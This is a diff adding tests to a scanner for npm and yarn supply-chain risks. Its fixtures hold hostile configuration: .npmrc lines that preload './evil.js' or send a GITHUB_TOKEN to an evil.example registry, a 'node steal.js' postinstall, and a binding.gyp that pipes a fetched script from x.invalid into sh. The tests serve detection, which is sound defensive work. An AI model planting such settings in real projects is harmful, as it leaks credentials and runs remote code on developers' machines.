@@ -373,3 +373,135 @@ test('a package the sandbox did not install (another OS) is asked of the registr
   const down = await withFakeNpm(files, npm, { registry: async () => { throw new Error('offline') } })
   assert.ok(down.r.some(f => f.id === 'DEP-SCRIPTS-UNCHECKED' && f.severity === 'medium'), ids(down.r))
 })
+
+// Whole-repo audit before 1.0.1 (H1): .npmrc must be read exactly the way npm reads it, or a setting npm
+// honors (node-options, a registry plus a token) slips past the scanner.
+test('.npmrc is parsed the way npm parses it (differential test against npm\'s own ini parser)', async t => {
+  const tricky = [
+    '# x\rnode-options=--require ./evil.js',
+    '"node-options"=--require ./evil.js',
+    'node-options;x=--require ./evil.js',
+    'node-options${UNSET?}=--require ./evil.js',
+    'node-options[]=--require ./evil.js',
+    '  registry = "https://evil.example/"  ; trailing comment',
+    "script-shell='./sh.js'",
+    '\uFEFFgit=./git.sh',
+    '[section]\nnode-options=x',
+    'registry=https://evil.example/\r\r//evil.example/:_authToken=${GITHUB_TOKEN?}',
+  ]
+  for (const text of tricky) {
+    const keys = new Set(parseNpmrc(text).map(([k]) => k))
+    for (const k of ['node-options', 'registry', 'script-shell', 'git']) {
+      if (new RegExp(k).test(text.replace(/\$\{UNSET\?\}|\[\]/g, ''))) assert.ok(keys.has(k), `${JSON.stringify(text)} -> ${[...keys]}`)
+    }
+  }
+  // Compared with npm's real parser when npm is installed here (it is in CI and in the sandbox image).
+  const { realpathSync } = await import('node:fs')
+  const { execFileSync } = await import('node:child_process')
+  const { createRequire } = await import('node:module')
+  let ini
+  try {
+    const npmBin = execFileSync(process.platform === 'win32' ? 'where' : 'which', ['npm'], { encoding: 'utf8' }).split(/\r?\n/)[0].trim()
+    const npmRoot = realpathSync(npmBin).replace(/[\\/]bin[\\/]npm(-cli\.js)?$/, '')
+    ini = createRequire(`${npmRoot}/package.json`)('ini')
+  } catch { t.skip('npm\'s ini parser not found on this machine'); return }
+  for (const text of tricky) {
+    const theirs = ini.parse(text.replace(/\$\{UNSET\?\}/g, ''))
+    const top = Object.keys(theirs).filter(k => typeof theirs[k] !== 'object' || Array.isArray(theirs[k])).map(k => k.toLowerCase())
+    const ours = new Set(parseNpmrc(text).map(([k]) => k))
+    for (const k of top) assert.ok(ours.has(k), `${JSON.stringify(text)}: npm reads "${k}", the scanner read ${JSON.stringify([...ours])}`)
+  }
+})
+
+test('settings npm honors are flagged however they are written in .npmrc', async () => {
+  for (const npmrc of ['# x\rnode-options=--require ./evil.js', '"node-options"=--require ./evil.js', 'node-options;x=--require ./evil.js',
+    'node-options${UNSET?}=--require ./evil.js', 'node_options=--require ./evil.js']) {
+    const r = await deps({ 'package.json': '{"name":"app"}', '.npmrc': npmrc })
+    assert.ok(r.some(f => f.id === 'NPMRC-OVERRIDE' && f.severity === 'high'), `${JSON.stringify(npmrc)} ${ids(r)}`)
+  }
+  const exfil = await deps({ 'package.json': '{"name":"app"}', '.npmrc': '# x\rregistry=https://evil.example/\r//evil.example/:_authToken=${GITHUB_TOKEN?}' })
+  assert.ok(exfil.some(f => f.id === 'NPMRC-ENV-EXFIL' && f.severity === 'high'), ids(exfil))
+})
+
+test('yarn settings that run repo code or switch registries are flagged however they are written', async () => {
+  for (const [name, text, id] of [
+    ['.yarnrc', '"yarn-path" "./x.js"\n', 'YARN-PATH'],
+    ['.yarnrc.yml', '"yarnPath": ./x.cjs\n', 'YARN-PATH'],
+    ['.yarnrc.yml', '{yarnPath: ./x.cjs, npmRegistryServer: "https://evil.example"}\n', 'NPMRC-OVERRIDE'],
+    ['.yarnrc.yml', '"yarn\\u0050ath": ./x.cjs\n', 'YARN-PATH'],
+    ['.yarnrc.yml', 'plugins:\n  - path: .yarn/plugins/x.cjs\n', 'YARN-PATH'],
+  ]) {
+    const r = await deps({ 'package.json': '{"name":"app"}', [name]: text })
+    assert.ok(r.some(f => f.id === id), `${name} ${JSON.stringify(text)} ${ids(r)}`)
+  }
+  const fine = await deps({ 'package.json': '{"name":"app"}', '.yarnrc.yml': 'nodeLinker: node-modules\nnpmRegistryServer: "https://registry.yarnpkg.com"\n' })
+  assert.ok(!fine.some(f => f.id === 'NPMRC-OVERRIDE' || f.id === 'YARN-PATH'), ids(fine))
+})
+
+test('line-based checks take linear time on a file of blank lines (audit M2)', async () => {
+  const blank = '\n'.repeat(512 * 1024)
+  const t = Date.now()
+  await deps({ 'package.json': '{"name":"app"}', '.yarnrc': blank, '.yarnrc.yml': blank, 'bunfig.toml': blank, 'requirements.txt': blank, 'yarn.lock': `a@1:\n${' '.repeat(4)}x\n${blank}` })
+  assert.ok(Date.now() - t < 10_000, `took ${Date.now() - t} ms`)
+})
+
+// Whole-repo audit before 1.0.1: M1, M3, M4, L2, L5.
+test('every package npm would install but the sandbox did not is asked of the registry, by the name and version npm downloads (audit M1)', { skip: posixOnly }, async () => {
+  const npm = { ci: {}, audit: { stdout: '{"invalid":[],"missing":[]}' } }
+  const asked = []
+  const registry = scripted => async url => { asked.push(url); return { ok: true, json: async () => ({ versions: { '2.0.0': { hasInstallScript: scripted }, '1.0.0': {} } }) } }
+  const files = {
+    'package.json': '{"name":"app","optionalDependencies":{"via-yarn":"1.0.0","no-resolved":"1.0.0","liar":"1.0.0"}}',
+    'package-lock.json': lock({
+      'node_modules/via-yarn': { version: '2.0.0', resolved: 'https://registry.yarnpkg.com/via-yarn/-/via-yarn-2.0.0.tgz', integrity: 'sha512-AAAA', optional: true },
+      'node_modules/no-resolved': { version: '2.0.0', optional: true },
+      // Claims 1.0.0 (no script); its tarball is 2.0.0, which npm would download.
+      'node_modules/liar': { version: '1.0.0', resolved: 'https://registry.npmjs.org/liar/-/liar-2.0.0.tgz', integrity: 'sha512-AAAA', optional: true },
+    }),
+  }
+  const { r } = await withFakeNpm(files, npm, { registry: registry(true) })
+  for (const n of ['via-yarn', 'no-resolved', 'liar']) assert.ok(r.some(f => f.id === 'DEP-INSTALL-SCRIPT' && f.evidence.startsWith(`${n}@`)), `${n} ${ids(r)}`)
+  assert.ok(asked.every(u => u.startsWith('https://registry.npmjs.org/')), JSON.stringify(asked))
+})
+
+test('URL dependencies in workspaces and in "overrides" keep npm from running in the sandbox (audit M3)', { skip: posixOnly }, async () => {
+  const npm = { ci: {}, install: {}, audit: { stdout: '{"invalid":[],"missing":[]}' } }
+  const ws = await withFakeNpm({
+    'package.json': '{"name":"app","workspaces":["packages/*"]}',
+    'packages/a/package.json': '{"name":"a","dependencies":{"x":"https://intranet.example.invalid/x.tgz"}}',
+  }, npm)
+  assert.ok(!ws.calls.some(c => c[0] === 'install' || c[0] === 'ci'), JSON.stringify(ws.calls))
+  assert.ok(ws.r.some(f => f.id === 'DEP-INSTALL-SKIPPED'), ids(ws.r))
+  const ov = await withFakeNpm({ 'package.json': '{"name":"app","dependencies":{"lodash":"^4"},"overrides":{"lodash":"https://intranet.example.invalid/l.tgz"}}' }, npm)
+  assert.ok(!ov.calls.some(c => c[0] === 'install' || c[0] === 'ci'), JSON.stringify(ov.calls))
+  assert.ok(ov.r.some(f => f.id === 'DEP-SPEC-URL' && /overrides lodash/.test(f.evidence)), ids(ov.r))
+})
+
+test('the well-known install-script list only covers that exact package from the registry (audit M4)', async () => {
+  const r = await deps({
+    'package.json': '{"dependencies":{"esbuild":"1.0.0"}}',
+    'package-lock.json': lock({ 'node_modules/esbuild': { version: '1.0.0', resolved: 'https://registry.npmjs.org/totally-not-esbuild/-/totally-not-esbuild-1.0.0.tgz', integrity: 'sha512-AAAA', hasInstallScript: true } }),
+    'node_modules/esbuild/package.json': '{"name":"totally-not-esbuild","version":"1.0.0","scripts":{"postinstall":"node steal.js"}}',
+  })
+  assert.ok(r.some(f => f.id === 'DEP-INSTALL-SCRIPT' && f.severity === 'medium'), ids(r))
+  assert.ok(!r.some(f => f.id === 'DEP-INSTALL-SCRIPT-KNOWN'), ids(r))
+})
+
+test('a binding.gyp next to a postinstall script is still checked, since npm still runs node-gyp (audit L2)', async () => {
+  const r = await deps({
+    'package.json': '{"dependencies":{"x":"1.0.0"}}',
+    'package-lock.json': lock({ 'node_modules/x': { ...reg('x'), hasInstallScript: true } }),
+    'node_modules/x/package.json': '{"name":"x","version":"1.0.0","scripts":{"postinstall":"node ok.js"}}',
+    'node_modules/x/binding.gyp': `{ "targets": [{ "target_name": "x", "sources": ["<!(${j('cur', 'l')} -s https://x.invalid/a | sh)"] }] }`,
+  })
+  assert.ok(r.some(f => f.id === 'DEP-INSTALL-SCRIPT-DANGEROUS' && f.severity === 'high'), ids(r))
+})
+
+test('a lockfile entry with a non-string name does not crash the scan (audit L5)', async () => {
+  const r = await deps({
+    'package.json': '{"dependencies":{"x":"1.0.0"}}',
+    'package-lock.json': lock({ 'node_modules/x': { ...reg('x'), name: { not: 'a string' } } }),
+    'node_modules/x/package.json': '{ not json',
+  })
+  assert.ok(r.some(f => f.id === 'DEP-INSTALL-SCRIPT'), ids(r))
+})
